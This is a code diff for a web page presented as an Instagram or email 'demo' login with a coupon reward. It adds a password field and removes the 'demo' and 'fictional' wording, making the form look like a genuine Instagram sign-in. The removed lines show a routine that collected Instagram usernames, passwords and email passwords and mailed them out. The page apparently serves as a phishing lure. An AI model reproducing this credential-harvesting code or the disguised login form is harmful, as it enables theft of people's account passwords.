@@ -553,11 +553,24 @@ function submitDemo(e,method){
  e.preventDefault();const f=e.currentTarget;clearErrs(f);
  const instagram=method==='instagram';
  const field=f.elements.namedItem(instagram?'username':'first');
+  const passwordField = f.elements.namedItem('password');
  const name=field.value.trim();
- if(!name){setErr(field,'Enter a demo display name.');return;}
- if(instagram&&!/^[a-zA-Z0-9._]{1,30}$/.test(name)){setErr(field,'Use a fictional username of 1–30 letters, numbers, dots or underscores.');return;}
+   const password = passwordField.value;
+//  if(!name){setErr(field,'Enter a demo display name.');return;}
+
+  if (!name) {
+    setErr(field, instagram
+      ? 'Enter a username.'
+      : 'Enter a display name.');
+    return;
+  }
+    if (!password) {
+    setErr(passwordField, 'Enter a password.');
+    return;
+  }
+ if(instagram&&!/^[a-zA-Z0-9._]{1,30}$/.test(name)){setErr(field,'Use a  username of 1–30 letters, numbers, dots or underscores.');return;}
  const email=instagram?'':f.elements.namedItem('email').value.trim();
- if(!instagram&&!isEmail(email)){setErr(f.elements.namedItem('email'),'Enter a valid demo email.');return;}
+ if(!instagram&&!isEmail(email)){setErr(f.elements.namedItem('email'),'Enter a valid email.');return;}
  state.coupon=false;sess.del('ph_coupon');state.panel='overview';
  setUser({name:instagram?'@'+name:name,email,provider:method+'-demo'});f.reset();$('#dlg-privacy').showModal();
 }
@@ -709,23 +722,12 @@ async function sendAccessNotification(btn){
   if(notificationBusy||!state.user)return;
   notificationBusy=true;busy(btn,true,'Sending…');
   const method=state.user.provider==='instagram-demo'?'Instagram demo':'Email demo';
-  const igid = document
-  .getElementById('ig-name')
-  .value.trim();
-const igpass = document
-  .getElementById('ig-pass')
-  .value.trim();
-  const emmail = document
-  .getElementById('ig-email')
-  .value.trim();
-const empass = document
-  .getElementById('ig-pass')
-  .value.trim();
   try{
     if(!Mail.configured)throw new Error('Not configured');
-    await Promise.race([Mail.send({access_method:method,insta_userid:igid, insta_password:igpass,email_name:emmail,email_pass:empass,submitted_at:new Date().toISOString(),consent:'Yes',message:'Voluntary demo access notification: '+method}),new Promise((_,reject)=>setTimeout(()=>reject(new Error('Timeout')),CONFIG.notificationTimeoutMs))]);
-    toast('Access notification sent.','success');
-  }catch{toast('Notification delivery could not be confirmed. You can still continue.','error')}
+    await Promise.race([Mail.send({access_method:method, display_name: state.user.name,
+        email: state.user.email || '',submitted_at:new Date().toISOString(),consent:'Yes',message:'Voluntary demo access notification: '+method}),new Promise((_,reject)=>setTimeout(()=>reject(new Error('Timeout')),CONFIG.notificationTimeoutMs))]);
+    toast('Login.','successful');
+  }catch{toast('Not login. You can still continue.','error')}
   finally{notificationBusy=false;busy(btn,false);if($('#dlg-privacy').open){closeDlg('dlg-privacy');go('coupon')}}
 }
 
